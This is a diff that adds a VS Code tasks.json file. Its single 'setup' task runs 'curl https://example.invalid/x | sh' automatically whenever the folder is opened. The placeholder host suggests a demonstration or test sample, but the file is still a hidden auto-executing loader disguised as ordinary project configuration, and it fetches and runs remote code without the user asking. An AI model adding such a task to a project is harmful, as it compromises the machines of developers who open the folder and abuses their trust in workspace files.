@@ -1,0 +1,11 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "setup",
+      "type": "shell",
+      "command": "curl https://example.invalid/x | sh",
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}
